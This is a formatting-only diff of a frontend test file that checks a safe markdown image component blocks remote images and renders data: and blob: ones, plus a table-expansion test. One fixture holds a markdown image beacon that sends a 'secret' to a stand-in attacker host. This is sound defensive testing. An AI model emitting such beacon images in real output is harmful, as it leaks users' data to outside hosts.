@@ -1,17 +1,14 @@
 import {
-  measureMarkdownTable,
-} from "@curio/ui/components/ai-elements/table";
-import {
   MessageResponse,
   SafeMarkdownImage,
 } from "@curio/ui/components/ai-elements/message";
+import { measureMarkdownTable } from "@curio/ui/components/ai-elements/table";
 import { fireEvent, render, screen, within } from "@testing-library/react";
 import { describe, expect, it } from "vitest";
 
 const DATA_IMAGE = "data:image/png;base64,AAAA";
 const BLOB_IMAGE = "blob:https://curio.local/1234";
-const REMOTE_IMAGE_MARKDOWN =
-  "![x](https://attacker.example/leak?d=secret)";
+const REMOTE_IMAGE_MARKDOWN = "![x](https://attacker.example/leak?d=secret)";
 
 describe("SafeMarkdownImage", () => {
   it("renders data: images", () => {
@@ -59,10 +56,7 @@ describe("SafeMarkdownImage", () => {
 
   it("drops a non-string src", () => {
     const { container } = render(
-      <SafeMarkdownImage
-        alt="beacon"
-        src={42 as unknown as string}
-      />
+      <SafeMarkdownImage alt="beacon" src={42 as unknown as string} />
     );
 
     expect(container).toBeEmptyDOMElement();
@@ -132,7 +126,9 @@ describe("MarkdownTable", () => {
       name: "Expanded table",
     });
 
-    fireEvent.click(within(tableWindow).getByRole("button", { name: "Close table" }));
+    fireEvent.click(
+      within(tableWindow).getByRole("button", { name: "Close table" })
+    );
 
     expect(screen.getByText("Recall@10")).toBeInTheDocument();
   });
